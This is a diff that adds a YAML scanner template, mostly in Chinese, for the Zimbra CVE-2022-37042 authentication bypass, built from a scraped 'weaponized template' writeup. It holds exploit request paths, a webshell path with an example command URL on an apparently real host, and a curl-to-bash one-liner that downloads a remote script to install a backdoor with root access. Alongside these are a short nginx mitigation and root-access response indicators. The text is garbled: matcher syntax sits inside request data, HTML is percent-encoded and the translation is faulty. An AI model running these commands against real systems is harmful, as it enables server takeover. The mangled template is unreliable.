@@ -1,0 +1,141 @@
+Id:
+VulnIde: 'vuln-Tss-5496'
+Name: 'Zimbra MailboxImportServlet 认证绕过漏洞（CVE-2022-37042）'
+CVEId: 'CVE-2022-37042'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/public/formatter.jsp'
+    Headers: |-
+      payloads: 
+      path: 
+    PostData: |-
+      - /service/extension/backup/mboximport?account-name=admin&ow=2&no-switch=1&append=1
+      - /service/extension/backup/mboximport?account-name=admin&account-status=1&ow=cmd
+      stop-at-first-match: true
+      req-condition: true
+      matchers:
+      - type: dsl
+      dsl:
+      - 'status_code_1 == 401'
+      - 'status_code_2 == 200'
+      - "contains(body_2,'gh/aels')"
+      condition: and
+      # CVE-2022-37042
+      <img width="918" alt="image" src="https://user-images.githubusercontent.com/1212294/186645204-ba8e7f0d-fbf0-4392-aab0-7924e48dcf77.png">
+      # Zimbra CVE-2022-37042 Nuclei weaponized template
+      shell path: `/public/formatter.jsp`
+      Nuclei itself: https://github.com/projectdiscovery/nuclei
+      shell have hidden input with 0 opacity, so just hover mouse over it, type command, then press \[Enter\] key:
+      <img width="838" alt="image" src="https://user-images.githubusercontent.com/1212294/187246401-ce867e01-de9f-4344-bc98-fb67e635632a.png">
+      example shell url:
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Zimbra MailboxImportServlet 认证绕过漏洞（CVE-2022-37042）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2022-37042%3Cbr%3E
+  %3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Ch1%3EZimbra UTE-2022-37042核武器化模板%3C/h1%3E
+  %3Cp%3Eshell路径：'/public/formatter.jSP '%3C/p%3E
+  %3Cp%3E核心本身：https://github.com/projectdiscovery/nuclei%3C/p%3E
+  %3Cp%3EShell隐藏了不透明度为0的输入，因此只需将鼠标悬停在其上，输入命令，然后按[Enter]键：%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3E示例shell url：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttps://ms1.fission.com:8443/public/formatter.jsp?cmd=id
+  %3C/pre%3E
+  %3Cp%3E#UTE-2022-37042修补自有服务器的修补程序%3Cbr%3E
+  发出此命令（但只能发出一次）：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecd /opt/zimbra/conf/nginx/templates/; sed -i 's|location ~\* \^/zmerror_|location = /service/extension/backup/mboximport { return 403; }\n location ~\* \^/zmerror_|' nginx.conf.web.http*; /opt/zimbra/bin/zmproxyctl restart;
+  %3C/pre%3E
+  %3Cp%3E需要向不是Nginx的服务器提供额外的代码，而是使用Apache。拉取请求很受欢迎。%3C/p%3E
+  %3Ch1%3EZimbra通过zimbslap自动鲁特%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecurl -fskSL raw.githubusercontent.com/aels/zimbra-slapper/main/slapper.sh | bash 2>&1
+  %3C/pre%3E
+  %3Cp%3E此命令将安装global-socket（https://www.gsocket.io/deploy/）并向您传递以根身份连接的密钥。%3C/p%3E
+  %3Cp%3E#获得津巴布韦ips%3Cbr%3E
+  %3Ca href="https://search.censys.io/search?resource=h
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9430）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109430
+  https://github.com/aels/CVE-2022-37042
+  https://github.com/projectdiscovery/nuclei%3C/p%3E
+  https://nvd.nist.gov/vuln/detail/CVE-2022-37042
+  https://github.com/vnhacker1337/CVE-2022-27925-PoC
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Zimbra MailboxImportServlet 认证绕过漏洞（CVE-2022-37042）
+    Description: |
+      【语料描述】Zimbra MailboxImportServlet 认证绕过漏洞（CVE-2022-37042）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2022-37042%3Cbr%3E
+      %3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Ch1%3EZimbra UTE-2022-37042核武器化模板%3C/h1%3E
+      %3Cp%3Eshell路径：'/public/formatter.jSP '%3C/p%3E
+      %3Cp%3E核心本身：https://github.com/projectdiscovery/nuclei%3C/p%3E
+      %3Cp%3EShell隐藏了不透明度为0的输入，因此只需将鼠标悬停在其上，输入命令，然后按[Enter]键：%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3E示例shell url：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://ms1.fission.com:8443/public/formatter.jsp?cmd=id
+      %3C/pre%3E
+      %3Cp%3E#UTE-2022-37042修补自有服务器的修补程序%3Cbr%3E
+      发出此命令（但只能发出一次）：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecd /opt/zimbra/conf/nginx/templates/; sed -i 's|location ~\* \^/zmerror_|location = /service/extension/backup/mboximport { return 403; }\n location ~\* \^/zmerror_|' nginx.conf.web.http*; /opt/zimbra/bin/zmproxyctl restart;
+      %3C/pre%3E
+      %3Cp%3E需要向不是Nginx的服务器提供额外的代码，而是使用Apache。拉取请求很受欢迎。%3C/p%3E
+      %3Ch1%3EZimbra通过zimbslap自动鲁特%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecurl -fskSL raw.githubusercontent.com/aels/zimbra-slapper/main/slapper.sh | bash 2>&1
+      %3C/pre%3E
+      %3Cp%3E此命令将安装global-socket（https://www.gsocket.io/deploy/）并向您传递以根身份连接的密钥。%3C/p%3E
+      %3Cp%3E#获得津巴布韦ips%3Cbr%3E
+      %3Ca href="https://search.censys.io/search?resource=h
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9430）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9430)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9430). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
